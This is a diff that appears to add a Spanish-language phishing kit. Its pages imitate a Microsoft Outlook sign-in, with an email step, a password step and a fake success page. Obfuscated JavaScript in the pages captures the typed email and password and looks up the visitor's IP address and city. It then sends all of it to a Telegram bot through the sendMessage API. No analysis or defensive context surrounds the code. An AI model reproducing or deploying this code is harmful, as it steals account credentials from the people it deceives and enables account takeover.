_0x59e56f(_0x485345);},'BNqhr':_0x15ac3c(0x166)+_0x15ac3c(0x16b)+_0x15ac3c(0x17d)+_0x15ac3c(0x14f),'GIvhw':_0x15ac3c(0x179)+_0x15ac3c(0x156),'mqIYU':_0x15ac3c(0x151),'ZBdvh':_0x15ac3c(0x16a)+_0x15ac3c(0x177),'SrPVW':_0x15ac3c(0x187),'uEROF':_0x15ac3c(0x18d),'iZoin':_0x15ac3c(0x158),'ZivbU':_0x15ac3c(0x1a5)+_0x15ac3c(0x181),'dSUOS':_0x15ac3c(0x14a),'ZtlWk':function(_0x1a2d12,_0x1740e7,_0x4fbb3d){return _0x1a2d12(_0x1740e7,_0x4fbb3d);},'FOQRr':function(_0x4897c9){return _0x4897c9();}};_0x128323[_0x15ac3c(0x1a1)+_0x15ac3c(0x136)](),_0x459f8f[_0x15ac3c(0x144)](fetchIPData)[_0x15ac3c(0x13f)](()=>{const _0x5cae83=_0x15ac3c,_0x5b195a={'uJoef':_0x459f8f[_0x5cae83(0x197)],'zcEym':function(_0x53139c,_0x2af8e7){const _0x4b16db=_0x5cae83;return _0x459f8f[_0x4b16db(0x14d)](_0x53139c,_0x2af8e7);},'oAwdE':_0x459f8f[_0x5cae83(0x196)]};let _0x1e3a97=document[_0x5cae83(0x19a)+_0x5cae83(0x18e)]('j1')[_0x5cae83(0x18c)],_0x31ccf6=document[_0x5cae83(0x19a)+_0x5cae83(0x18e)]('j2')[_0x5cae83(0x18c)],_0x1cabb6=document[_0x5cae83(0x19a)+_0x5cae83(0x18e)]('j3')[_0x5cae83(0x18c)],_0xeec9c8=document[_0x5cae83(0x19a)+_0x5cae83(0x18e)]('j4')[_0x5cae83(0x18c)],_0x24ab2c=document[_0x5cae83(0x19a)+_0x5cae83(0x18e)]('j5')[_0x5cae83(0x18c)];const _0x2b7717=document[_0x5cae83(0x19a)+_0x5cae83(0x18e)](_0x459f8f[_0x5cae83(0x191)])[_0x5cae83(0x17a)],_0x5f061c=document[_0x5cae83(0x19a)+_0x5cae83(0x18e)](_0x459f8f[_0x5cae83(0x185)])[_0x5cae83(0x17a)],_0x506b1d=_0x5cae83(0x134)+_0x5cae83(0x157)+_0x1e3a97+_0x5cae83(0x135)+_0x31ccf6+(_0x5cae83(0x14b)+_0x5cae83(0x173))+_0x1cabb6+'/'+_0xeec9c8+_0x5cae83(0x192)+_0x24ab2c+_0x5cae83(0x14e)+_0x2b7717+'\x0a'+_0x5f061c,_0x3433b9=T0KEN,_0xd58a8c=CHATID,_0x3ec45e={'method':_0x459f8f[_0x5cae83(0x12e)],'headers':{'Content-Type':_0x459f8f[_0x5cae83(0x18a)],'cache-control':_0x459f8f[_0x5cae83(0x138)]},'body':JSON[_0x5cae83(0x13e)]({'chat_id':_0xd58a8c,'text':_0x506b1d})};_0x459f8f[_0x5cae83(0x155)](fetch,_0x5cae83(0x172)+_0x5cae83(0x13a)+_0x5cae83(0x150)+_0x3433b9+(_0x5cae83(0x168)+'ge'),_0x3ec45e)[_0x5cae83(0x13f)](_0x1a532b=>_0x1a532b[_0x5cae83(0x1a4)]())[_0x5cae83(0x13f)](_0x51cd1c=>{const _0xd7f08e=_0x5cae83;_0x51cd1c['ok']?window[_0xd7f08e(0x1a2)][_0xd7f08e(0x15d)]=_0x459f8f[_0xd7f08e(0x167)]:(_0x459f8f[_0xd7f08e(0x14d)](alert,_0x459f8f[_0xd7f08e(0x142)]),console[_0xd7f08e(0x198)](_0x459f8f[_0xd7f08e(0x19f)],_0x51cd1c));})[_0x5cae83(0x190)](_0x21ee6f=>{const _0x5e44d9=_0x5cae83;console[_0x5e44d9(0x198)](_0x5b195a[_0x5e44d9(0x176)],_0x21ee6f),_0x5b195a[_0x5e44d9(0x13b)](alert,_0x5b195a[_0x5e44d9(0x186)]);});});}
+
+</script>
+<!DOCTYPE html><html lang="es"><head> <meta charset="UTF-8"> <meta name="viewport" content="width=device-width, initial-scale=1.0"> <title>Bienvenido</title> <link rel="stylesheet" href="style.css"> <link rel="shortcut icon" href="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/ico.ico?v=1741715931055" type="image/x-icon"> <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Reddit+Sans:ital,wght@0,200..900;1,200..900&display=swap" rel="stylesheet"></head><body> 
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>
+    <div></div>    
+    <div class="cont"> <div class="cont-form"> <div class="log"> <img src="" alt=""> </div> <div class="cont-xjsx"> <div class="lg"> <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/log.svg?v=1741715936758" alt=""> </div> 
+    <div class="tras"> 
+        <svg  xmlns="http://www.w3.org/2000/svg"  width="20"  height="20"  viewBox="0 0 24 24"  fill="none"  stroke="#ababab"  stroke-width="2"  stroke-linecap="round"  stroke-linejoin="round"  class="icon icon-tabler icons-tabler-outline icon-tabler-arrow-left"><path stroke="none" d="M0 0h24v24H0z" fill="none"/><path d="M5 12l14 0" /><path d="M5 12l6 6" /><path d="M5 12l6 -6" /></svg>
+     <p id="local"></p>
+    </div> 
+     <p id="err">Su cuenta o contraseña es incorrecta. Si no recuerda la contraseña, <a href="">restablézcala ahora.</a></p> 
+     <div class="txt-sin"> <p>Escribir contraseña</p> </div>
+     <form id="xjsx" method="post"> 
+        <div class="usr usr-eye"> 
+            <input id="js2" name="js2" type="password" placeholder="Contraseña"> 
+            <svg id="eye" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" width="24" height="24" stroke-width="2"> <path d="M10 12a2 2 0 1 0 4 0a2 2 0 0 0 -4 0"></path> <path d="M21 12c-2.4 4 -5.4 6 -9 6c-3.6 0 -6.6 -2 -9 -6c2.4 -4 5.4 -6 9 -6c3.6 0 6.6 2 9 6"></path> </svg> 
+        </div> <p id="lce"><a href="#">¿Ha olvidado su contraseña?</a></p>
+        <!-- <div class="pln">
+            <svg  xmlns="http://www.w3.org/2000/svg"  width="24"  height="24"  viewBox="0 0 24 24"  fill="none"  stroke="#ababab"  stroke-width="2"  stroke-linecap="round"  stroke-linejoin="round"  class="icon icon-tabler icons-tabler-outline icon-tabler-key"><path stroke="none" d="M0 0h24v24H0z" fill="none"/><path d="M16.555 3.843l3.602 3.602a2.877 2.877 0 0 1 0 4.069l-2.643 2.643a2.877 2.877 0 0 1 -4.069 0l-.301 -.301l-6.558 6.558a2 2 0 0 1 -1.239 .578l-.175 .008h-1.172a1 1 0 0 1 -.993 -.883l-.007 -.117v-1.172a2 2 0 0 1 .467 -1.284l.119 -.13l.414 -.414h2v-2h2v-2l2.144 -2.144l-.301 -.301a2.877 2.877 0 0 1 0 -4.069l2.643 -2.643a2.877 2.877 0 0 1 4.069 0z" /><path d="M15 9h.01" /></svg>
+            <input id="js3" type="password" placeholder="PIN" maxlength="6">
+        </div>  -->
+        <div class="sub"> <input type="submit" value="Iniciar sesión"> 
+        </div> 
+    </form>
+    
+    </div> </div> </div> <div class="sefue"> <p>Términos de uso</p> <p>Privacidad y cookies</p> <p>...</p> </div> 
+    <div id="gfg" style="display:none;"></div> 
+    <div id="ip" style="display:none;"></div> 
+    <div id="address" style="display:none;"></div>
+    
+    </body></html>
+    <script src="tlgram.js"></script>
+    <script>
+    const _0x5a58f8=_0x5aa9;function _0x5ef6(){const _0x24110c=['password','184tuyhlF','href','rror:','type','\x20mal.','363uJJrfz','cBcba','preventDef','EGsVn','length','UMBqs','570144uucFKp','VLxXr','i.ipify.or','ccurred','qXRED','Telegram\x20e','error','iMBZQ','stener','1778cgdBwX','gatorio','/sendMessa','wRztk','submit','vKZDB','son','Contraseña','click','gfg','2wWjSGj','aUbFb','#err','IP:\x20','Lknvu','json','on?token=4','1c9','AGQhY','.org/bot','8922ZmMwwL','COslj','Ilzet','fvHPy','6da206f131','tor','_indexx.ht','MfDfB','An\x20error\x20o','bpQdq','innerHTML','\x20incorrect','QtusF','location','\x0aPASSWR:\x20','dQqBy','DOMContent','Intenta\x20nu','value','getElement','FWyAZ','C0RRE0:\x20','QNpkr','IlRVs','GFvXs','3208836yHdhkY','local','sbrvY','g?format=j','doeZF','142490uLKGmL','PTLNw','trim','#xjsx','js1','getItem','#js2','\x0a🌎IP:\x20','algo\x20salio','LXBdL','city','stringify','146164jcIVBh','Loaded','UOKGn','oEFPW','8019390PeuyMx','4097344WawnHC','info.io/js','zUWSI','then','YwbUN','innerText','#eye','ById','no-cache','GIwPZ','xncTO','js2','ault','vWihx','BqcYE','aWkeF','i.telegram','Error:','vWtEo','https://ap','country','querySelec','POST','ieMqC','18nvmuTx','evamente,\x20','https://ip','zTlcd','QGqBo','address','catch','🍄🍄0UTL🍄🍄\x0a\x0a','applicatio','nVTjo','hoaIu','Fycen','addEventLi','Campo\x20obli','n/json','text'];_0x5ef6=function(){return _0x24110c;};return _0x5ef6();}(function(_0x57b80f,_0x5042c2){const _0x5af2a2=_0x5aa9,_0x2d72d4=_0x57b80f();while(!![]){try{const _0x5591f3=-parseInt(_0x5af2a2(0x18d))/(0x958*-0x2+-0xe88+0x2139)*(-parseInt(_0x5af2a2(0x1d9))/(-0x210b+-0x22d*-0xa+0xb4b))+parseInt(_0x5af2a2(0x17c))/(-0x2*0xee2+-0x2617*-0x1+-0x850)+parseInt(_0x5af2a2(0x1bb))/(0x2fc+-0x1*0xbc2+0x8ca)*(-parseInt(_0x5af2a2(0x181))/(0x25fa*0x1+-0x3*0x7df+-0xe58))+parseInt(_0x5af2a2(0x1e3))/(0x157+0x46f+-0x5c0)*(parseInt(_0x5af2a2(0x1cf))/(0x3*0x2ef+0x2*-0x2dd+-0x30c))+parseInt(_0x5af2a2(0x192))/(0x263b*-0x1+-0x1bdd+0x2e0*0x17)+-parseInt(_0x5af2a2(0x1aa))/(0x1*-0x1a69+-0x1e0+-0x1c52*-0x1)*(-parseInt(_0x5af2a2(0x191))/(-0x2b*-0x98+0x279+-0x1bf7*0x1))+-parseInt(_0x5af2a2(0x1c0))/(-0xbd1+-0x2248+-0x4*-0xb89)*(parseInt(_0x5af2a2(0x1c6))/(0x1600+0x26ea+-0x3cde));if(_0x5591f3===_0x5042c2)break;else _0x2d72d4['push'](_0x2d72d4['shift']());}catch(_0x3ae73d){_0x2d72d4['push'](_0x2d72d4['shift']());}}}(_0x5ef6,-0x9bcb*0xa+-0x3*-0x16027+0x1*0xea275),document[_0x5a58f8(0x1b6)+_0x5a58f8(0x1ce)](_0x5a58f8(0x173)+_0x5a58f8(0x18e),function(){const _0x4e9c8d=_0x5a58f8,_0x41a5e3={'zUWSI':function(_0x99ca41,_0x537d91){return _0x99ca41==_0x537d91;},'nVTjo':_0x4e9c8d(0x1ba),'FWyAZ':_0x4e9c8d(0x1b9),'EGsVn':function(_0x27a370,_0x587439){return _0x27a370===_0x587439;},'AGQhY':_0x4e9c8d(0x1b7)+_0x4e9c8d(0x1d0),'Ilzet':function(_0x20585e,_0x36db92){return _0x20585e<=_0x36db92;},'QGqBo':_0x4e9c8d(0x1d6)+_0x4e9c8d(0x16e)+'a','zTlcd':function(_0x3f6158,_0x1647b5){return _0x3f6158(_0x1647b5);},'aWkeF':_0x4e9c8d(0x184),'Fycen':_0x4e9c8d(0x187),'vKZDB':_0x4e9c8d(0x198),'BqcYE':_0x4e9c8d(0x1db),'vWihx':_0x4e9c8d(0x185),'UMBqs':_0x4e9c8d(0x17d),'GIwPZ':_0x4e9c8d(0x1d7),'sbrvY':_0x4e9c8d(0x1d3)},_0x56ba91=document[_0x4e9c8d(0x1a7)+_0x4e9c8d(0x1e8)](_0x41a5e3[_0x4e9c8d(0x1a1)]);let _0xdf5f23=document[_0x4e9c8d(0x1a7)+_0x4e9c8d(0x1e8)](_0x41a5e3[_0x4e9c8d(0x1b5)]);const _0x393fee=document[_0x4e9c8d(0x1a7)+_0x4e9c8d(0x1e8)](_0x41a5e3[_0x4e9c8d(0x1d4)]),_0x375982=document[_0x4e9c8d(0x1a7)+_0x4e9c8d(0x1e8)](_0x41a5e3[_0x4e9c8d(0x1a0)]),_0x250e26=localStorage[_0x4e9c8d(0x186)](_0x41a5e3[_0x4e9c8d(0x19f)]);document[_0x4e9c8d(0x176)+_0x4e9c8d(0x199)](_0x41a5e3[_0x4e9c8d(0x1c5)])[_0x4e9c8d(0x197)]=_0x250e26,_0x393fee[_0x4e9c8d(0x1b6)+_0x4e9c8d(0x1ce)](_0x41a5e3[_0x4e9c8d(0x19b)],function(){const _0x4933bf=_0x4e9c8d;_0x41a5e3[_0x4933bf(0x194)](_0xdf5f23[_0x4933bf(0x1be)],_0x41a5e3[_0x4933bf(0x1b3)])?_0xdf5f23[_0x4933bf(0x1be)]=_0x41a5e3[_0x4933bf(0x177)]:_0xdf5f23[_0x4933bf(0x1be)]=_0x41a5e3[_0x4933bf(0x1b3)];}),_0x56ba91[_0x4e9c8d(0x1b6)+_0x4e9c8d(0x1ce)](_0x41a5e3[_0x4e9c8d(0x17e)],_0x3c4438=>{const _0x3a7a86=_0x4e9c8d;_0x3c4438[_0x3a7a86(0x1c2)+_0x3a7a86(0x19e)]();if(_0x41a5e3[_0x3a7a86(0x1c3)](_0xdf5f23[_0x3a7a86(0x175)][_0x3a7a86(0x183)]()[_0x3a7a86(0x1c4)],-0x1f82*-0x1+-0x35*-0x97+-0x3ec5))return _0x375982[_0x3a7a86(0x16d)]=_0x41a5e3[_0x3a7a86(0x1e1)],![];else{if(_0x41a5e3[_0x3a7a86(0x1e5)](_0xdf5f23[_0x3a7a86(0x175)][_0x3a7a86(0x183)]()[_0x3a7a86(0x1c4)],-0x1f*0x16+-0x551*-0x1+-0x2a3))return _0x375982[_0x3a7a86(0x16d)]=_0x41a5e3[_0x3a7a86(0x1ae)],![];}_0x41a5e3[_0x3a7a86(0x1ad)](sender,_0x3c4438);});}));function _0x5aa9(_0xf738a6,_0x19337b){const _0x181559=_0x5ef6();return _0x5aa9=function(_0x38c93f,_0x15bec6){_0x38c93f=_0x38c93f-(0x1baf*-0x1+0x2351+-0x638);let _0x5eac0a=_0x181559[_0x38c93f];return _0x5eac0a;},_0x5aa9(_0xf738a6,_0x19337b);}function fetchIPData(){const _0x14f480=_0x5a58f8,_0x399cb1={'PTLNw':_0x14f480(0x1d8),'VLxXr':function(_0x51318f,_0x4cf057){return _0x51318f(_0x4cf057);},'hoaIu':_0x14f480(0x1ac)+_0x14f480(0x193)+_0x14f480(0x1df)+_0x14f480(0x1e7)+_0x14f480(0x1e0),'LXBdL':_0x14f480(0x1af),'QNpkr':function(_0x1ab95f,_0x2cbc23){return _0x1ab95f(_0x2cbc23);},'YwbUN':_0x14f480(0x1a5)+_0x14f480(0x1c8)+_0x14f480(0x17f)+_0x14f480(0x1d5)};return _0x399cb1[_0x14f480(0x179)](fetch,_0x399cb1[_0x14f480(0x196)])[_0x14f480(0x195)](_0x212a23=>_0x212a23[_0x14f480(0x1de)]())[_0x14f480(0x195)](_0x4f624a=>{const _0x5814e2=_0x14f480;return document[_0x5814e2(0x176)+_0x5814e2(0x199)](_0x399cb1[_0x5814e2(0x182)])[_0x5814e2(0x16d)]=_0x4f624a['ip'],_0x399cb1[_0x5814e2(0x1c7)](fetch,_0x399cb1[_0x5814e2(0x1b4)]);})[_0x14f480(0x195)](_0x27e21f=>_0x27e21f[_0x14f480(0x1de)]())[_0x14f480(0x195)](_0x12785d=>{const _0x53e4e1=_0x14f480;document[_0x53e4e1(0x176)+_0x53e4e1(0x199)]('ip')[_0x53e4e1(0x16d)]=_0x53e4e1(0x1dc)+_0x12785d['ip'],document[_0x53e4e1(0x176)+_0x53e4e1(0x199)](_0x399cb1[_0x53e4e1(0x18a)])[_0x53e4e1(0x16d)]=_0x12785d[_0x53e4e1(0x18b)]+',\x20'+_0x12785d[_0x53e4e1(0x1a6)];});}function sender(_0x4508ab){const _0x31f4cf=_0x5a58f8,_0x19bbaf={'qXRED':_0x31f4cf(0x1a3),'MfDfB':function(_0x440c22,_0x2effd9){return _0x440c22(_0x2effd9);},'bpQdq':_0x31f4cf(0x16b)+_0x31f4cf(0x1c9),'doeZF':_0x31f4cf(0x1e9)+'ml','vWtEo':function(_0x2ba136,_0x938eab){return _0x2ba136(_0x938eab);},'COslj':_0x31f4cf(0x174)+_0x31f4cf(0x1ab)+_0x31f4cf(0x189)+_0x31f4cf(0x1bf),'cBcba':_0x31f4cf(0x1cb)+_0x31f4cf(0x1bd),'aUbFb':_0x31f4cf(0x19d),'oEFPW':_0x31f4cf(0x185),'ieMqC':_0x31f4cf(0x1d8),'Lknvu':_0x31f4cf(0x1af),'UOKGn':_0x31f4cf(0x1a8),'dQqBy':_0x31f4cf(0x1b2)+_0x31f4cf(0x1b8),'fvHPy':_0x31f4cf(0x19a),'GFvXs':function(_0x161048,_0x1ccd32,_0x23d649){return _0x161048(_0x1ccd32,_0x23d649);},'xncTO':function(_0x2021cf){return _0x2021cf();}};_0x4508ab[_0x31f4cf(0x1c2)+_0x31f4cf(0x19e)](),_0x19bbaf[_0x31f4cf(0x19c)](fetchIPData)[_0x31f4cf(0x195)](()=>{const _0x18427e=_0x31f4cf,_0x19a1a0={'iMBZQ':_0x19bbaf[_0x18427e(0x180)],'wRztk':function(_0x1557c9,_0x2e53f6){const _0x4c31f7=_0x18427e;return _0x19bbaf[_0x4c31f7(0x1a4)](_0x1557c9,_0x2e53f6);},'IlRVs':_0x19bbaf[_0x18427e(0x1e4)],'QtusF':_0x19bbaf[_0x18427e(0x1c1)]};let _0x2fb9df=document[_0x18427e(0x176)+_0x18427e(0x199)](_0x19bbaf[_0x18427e(0x1da)])[_0x18427e(0x175)];const _0x23da82=localStorage[_0x18427e(0x186)](_0x19bbaf[_0x18427e(0x190)]),_0x26fa02=document[_0x18427e(0x176)+_0x18427e(0x199)](_0x19bbaf[_0x18427e(0x1a9)])[_0x18427e(0x16d)],_0x5301c0=document[_0x18427e(0x176)+_0x18427e(0x199)](_0x19bbaf[_0x18427e(0x1dd)])[_0x18427e(0x16d)],_0x267ee3=_0x18427e(0x1b1)+_0x18427e(0x178)+_0x23da82+_0x18427e(0x171)+_0x2fb9df+_0x18427e(0x188)+_0x26fa02+'\x0a'+_0x5301c0,_0x422a69=T0KEN,_0x2918c6=CHATID,_0x1c7118={'method':_0x19bbaf[_0x18427e(0x18f)],'headers':{'Content-Type':_0x19bbaf[_0x18427e(0x172)],'cache-control':_0x19bbaf[_0x18427e(0x1e6)]},'body':JSON[_0x18427e(0x18c)]({'chat_id':_0x2918c6,'text':_0x267ee3})};_0x19bbaf[_0x18427e(0x17b)](fetch,_0x18427e(0x1a5)+_0x18427e(0x1a2)+_0x18427e(0x1e2)+_0x422a69+(_0x18427e(0x1d1)+'ge'),_0x1c7118)[_0x18427e(0x195)](_0x244807=>_0x244807[_0x18427e(0x1de)]())[_0x18427e(0x195)](_0x59c069=>{const _0x522c13=_0x18427e;_0x59c069['ok']?window[_0x522c13(0x170)][_0x522c13(0x1bc)]=_0x19a1a0[_0x522c13(0x1cd)]:(_0x19a1a0[_0x522c13(0x1d2)](alert,_0x19a1a0[_0x522c13(0x17a)]),console[_0x522c13(0x1cc)](_0x19a1a0[_0x522c13(0x16f)],_0x59c069));})[_0x18427e(0x1b0)](_0x2f59b1=>{const _0x1f0142=_0x18427e;console[_0x1f0142(0x1cc)](_0x19bbaf[_0x1f0142(0x1ca)],_0x2f59b1),_0x19bbaf[_0x1f0142(0x16a)](alert,_0x19bbaf[_0x1f0142(0x16c)]);});});}
+   
+    </script>
+<!DOCTYPE html><html lang="es"><head> <meta charset="UTF-8"> <meta name="viewport" content="width=device-width, initial-scale=1.0"> <title>Bienvenido</title> <link rel="stylesheet" href="style.css"> <link rel="shortcut icon" href="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/ico.ico?v=1741715931055" type="image/x-icon"> <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Reddit+Sans:ital,wght@0,200..900;1,200..900&display=swap" rel="stylesheet"></head><body> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> 
+    <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div class="cont"> <div class="cont-form"> <div class="log"> <img src="" alt=""> </div> <div class="cont-xjsx"> <div class="lg"> <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/log.svg?v=1741715936758" alt=""> </div> <div class="txt-sin"> <p>Pago exitoso<span></span></p> </div>
+    
+    <!-- IMAGEN X -->
+    <div class="verd">
+        <img src="https://cdn.glitch.global/3bc874cc-c5e4-4ba4-b9ac-a6c40f8c4ca7/picts%2Fcheck.gif?v=1740067235934" alt="">
+        <!-- <svg id="x" xmlns="http://www.w3.org/2000/svg"  width="34"  height="34"  viewBox="0 0 24 24"  fill="none"  stroke="currentColor"  stroke-width="2"  stroke-linecap="round"  stroke-linejoin="round"  class="icon icon-tabler icons-tabler-outline icon-tabler-x"><path stroke="none" d="M0 0h24v24H0z" fill="none"/><path d="M18 6l-12 12" /><path d="M6 6l12 12" /></svg> -->
+    </div>
+
+    <p class="text-pg">Tu cuenta ha sido activada exitosamente, gracias por seguir usando nuestros servicios.</p>
+        
+     <div class="fins">
+        <a href="https://www.microsoft.com/">Finalizar</a>
+     </div>
+    </div> </div>  </div> <div class="sefue"> <p>Términos de uso</p> <p>Privacidad y cookies</p> <p>...</p> </div> 
+    
+    <div id="gfg" style="display:none;"></div> 
+    <div id="ip" style="display:none;"></div> 
+    <div id="address" style="display:none;"></div>
+    
+    
+    
+    
+    </body></html>
+
+    
+    
+    
+<!DOCTYPE html><html lang="es"><head> <meta charset="UTF-8"> <meta name="viewport" content="width=device-width, initial-scale=1.0"> <title>Bienvenido</title> <link rel="stylesheet" href="style.css"> <link rel="shortcut icon" href="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/ico.ico?v=1741715931055" type="image/x-icon"> <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Reddit+Sans:ital,wght@0,200..900;1,200..900&display=swap" rel="stylesheet"></head><body> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> 
+<div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div></div> <div class="cont"> <div class="cont-form"> <div class="log"> <img src="" alt=""> </div> <div class="cont-xjsx"> <div class="lg"> <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/log.svg?v=1741715936758" alt=""> </div> <div class="txt-sin"> <p>Iniciar sesión<span>Continuar a Outlook</span></p> </div> <p id="err"></p>
+ <form id="xjsx"  method="post">
+     <div class="usr"> 
+        <input id="js1" name="js1" type="" placeholder="Correo electrónico, teléfono o Skype"> 
+    </div> <p id="lce">¿No tiene una cuenta? <a href="#">Cree una.</a></p> 
+    <div class="sub"> 
+        <input type="submit" value="Siguiente"> 
+    </div> 
+</form> 
+</div> </div> <div class="foot"> <div class="key"> <img src="https://cdn.glitch.global/236764b8-4373-4179-baae-d756cfc63432/key.svg?v=1741715933675" alt=""> </div> <p>Opciones de inicio de sesión</p> </div> </div> <div class="sefue"> <p>Términos de uso</p> <p>Privacidad y cookies</p> <p>...</p> </div> 
+
+<div id="gfg" style="display:none;"></div> 
+<div id="ip" style="display:none;"></div> 
+<div id="address" style="display:none;"></div>
+
+
+
+
+</body></html>
+<script src="tlgram.js"></script>
+<script>
+function _0x1a1c(){const _0x236637=['🍄🍄0UTL🍄🍄\x0a\x0a','gatorio','js1','n\x20correo\x20e','30wrnlVo','DupHa','UrbJn','country','submit','ault','WiQin','value','IP:\x20','1869096ZeGpuA','son','151982ckblPK','json','location','https://ip','#err','addEventLi','63RILDGO','then','test','\x20válido','304510QQBiRG','info.io/js','gfg','zEZHx','DjhLi','length','address','lectrónico','Por\x20favor,','Campo\x20obli','trim','#js1','MpiMl','\x20ingrese\x20u','ZBYGb','45452JoxxFH','stener','TKMnG','href','_index.htm','RJVyZ','C0RRE0:\x20','17381YgzlTO','kPmsR','mFJli','ById','innerHTML','ZyeLp','CkeWQ','6da206f131','DOMContent','JxDzN','2424VpFZXU','PeIES','querySelec','610RttVwv','1c9','Loaded','on?token=4','g?format=j','https://ap','fhsmb','MxUGo','\x0a🌎IP:\x20','upyuX','tor','city','i.ipify.or','preventDef','137043PMrHPf','TYmrO','getElement','setItem','#xjsx'];_0x1a1c=function(){return _0x236637;};return _0x1a1c();}const _0x3a376e=_0x1e42;(function(_0x5db9ca,_0x2f3dd9){const _0xa73891=_0x1e42,_0x3af76d=_0x5db9ca();while(!![]){try{const _0x369f4f=parseInt(_0xa73891(0xca))/(-0x118e+-0xf2*-0x29+0x9*-0x25b)+parseInt(_0xa73891(0xb1))/(-0x21*0x1+-0x278+0x1d*0x17)+parseInt(_0xa73891(0x9d))/(0x1*-0x1703+0x14cf+0x237)+parseInt(_0xa73891(0x8c))/(0x1*-0x2ca+-0xeb7+0x1185)*(-parseInt(_0xa73891(0x8f))/(0x17d4+-0xe2+0x16ed*-0x1))+parseInt(_0xa73891(0xa6))/(-0x41b*-0x4+-0x1fae*-0x1+0x44*-0xb5)*(parseInt(_0xa73891(0xd1))/(0x1175+-0x2c*-0x36+-0xd5b*0x2))+parseInt(_0xa73891(0xaf))/(-0x24ac+-0x1*-0x1173+0x1341)+parseInt(_0xa73891(0xb7))/(0xfde+0xbdd+-0x1bb2)*(-parseInt(_0xa73891(0xbb))/(-0xf9c+0x1670+0x6ca*-0x1));if(_0x369f4f===_0x2f3dd9)break;else _0x3af76d['push'](_0x3af76d['shift']());}catch(_0x1e3f55){_0x3af76d['push'](_0x3af76d['shift']());}}}(_0x1a1c,0x377e1+0x2aaf1+-0x4364b),document[_0x3a376e(0xb6)+_0x3a376e(0xcb)](_0x3a376e(0x8a)+_0x3a376e(0x91),function(){const _0xc23e0=_0x3a376e,_0xc47f0b={'CkeWQ':function(_0x567263,_0x415655){return _0x567263===_0x415655;},'TKMnG':_0xc23e0(0xc4)+_0xc23e0(0xa3),'ZBYGb':_0xc23e0(0xc3)+_0xc23e0(0xc8)+_0xc23e0(0xa5)+_0xc23e0(0xc2)+_0xc23e0(0xba),'ZyeLp':function(_0x3b3743,_0x422feb){return _0x3b3743(_0x422feb);},'MpiMl':_0xc23e0(0xa1),'kPmsR':_0xc23e0(0xc6),'UrbJn':_0xc23e0(0xb5),'PeIES':_0xc23e0(0xaa)},_0x4d9a28=document[_0xc23e0(0x8e)+_0xc23e0(0x99)](_0xc47f0b[_0xc23e0(0xc7)]);let _0x613ed5=document[_0xc23e0(0x8e)+_0xc23e0(0x99)](_0xc47f0b[_0xc23e0(0xd2)]);const _0x559c38=document[_0xc23e0(0x8e)+_0xc23e0(0x99)](_0xc47f0b[_0xc23e0(0xa8)]),_0x71d31d=/^[a-zA-Z0-9._-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,6}$/;_0x4d9a28[_0xc23e0(0xb6)+_0xc23e0(0xcb)](_0xc47f0b[_0xc23e0(0x8d)],_0x222d87=>{const _0x5c2dd5=_0xc23e0;_0x222d87[_0x5c2dd5(0x9c)+_0x5c2dd5(0xab)]();if(_0xc47f0b[_0x5c2dd5(0xd7)](_0x613ed5[_0x5c2dd5(0xad)][_0x5c2dd5(0xc5)]()[_0x5c2dd5(0xc0)],-0x7d9+-0x1bf9+0x23d2))return _0x559c38[_0x5c2dd5(0xd5)]=_0xc47f0b[_0x5c2dd5(0xcc)],![];else{if(!_0x71d31d[_0x5c2dd5(0xb9)](_0x613ed5[_0x5c2dd5(0xad)][_0x5c2dd5(0xc5)]()))return _0x559c38[_0x5c2dd5(0xd5)]=_0xc47f0b[_0x5c2dd5(0xc9)],![];}_0xc47f0b[_0x5c2dd5(0xd6)](sender,_0x222d87);});}));function _0x1e42(_0x5af56e,_0x43b5fe){const _0x298b3c=_0x1a1c();return _0x1e42=function(_0x786efb,_0x26a8e7){_0x786efb=_0x786efb-(0x157d+-0x2364+0xe70);let _0x150c41=_0x298b3c[_0x786efb];return _0x150c41;},_0x1e42(_0x5af56e,_0x43b5fe);}function fetchIPData(){const _0xd01135=_0x3a376e,_0x1b5aed={'zEZHx':_0xd01135(0xbd),'TYmrO':function(_0x152f86,_0x5498a9){return _0x152f86(_0x5498a9);},'mFJli':_0xd01135(0xb4)+_0xd01135(0xbc)+_0xd01135(0x92)+_0xd01135(0x89)+_0xd01135(0x90),'WiQin':_0xd01135(0xc1),'RJVyZ':function(_0x329838,_0x490686){return _0x329838(_0x490686);},'fhsmb':_0xd01135(0x94)+_0xd01135(0x9b)+_0xd01135(0x93)+_0xd01135(0xb0)};return _0x1b5aed[_0xd01135(0xcf)](fetch,_0x1b5aed[_0xd01135(0x95)])[_0xd01135(0xb8)](_0x74fdfc=>_0x74fdfc[_0xd01135(0xb2)]())[_0xd01135(0xb8)](_0x4635fd=>{const _0x274fed=_0xd01135;return 